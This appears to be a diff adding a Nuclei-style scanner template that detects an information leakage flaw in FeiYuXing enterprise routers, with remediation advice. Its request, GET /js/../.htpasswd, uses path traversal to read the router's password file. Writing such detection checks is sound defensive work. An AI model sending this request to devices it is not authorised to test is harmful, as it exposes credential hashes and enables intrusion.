@@ -1,0 +1,30 @@
+id: feiyuxing-ent-router-infoleak
+name: FeiYuXing Enterprise Router - Information Leakage
+author: adeljck
+severity: high
+description: The FeiYuXing Enterprise Router Information Leakage Vulnerability is a critical flaw that allows unauthorized attackers to retrieve sensitive configuration details from the router.
+tags:
+- feiyuxing
+- info-leak
+- disclosure
+- vuln
+- nuclei
+info:
+  remediation: 'Update the frimware to the latest version. If your device is out of service.add path /js/../.htpasswd to your WAF.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /js/../.htpasswd
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/plain")
+    - contains_all(body, "$", ":")
+    - contains(server, "Router Web")
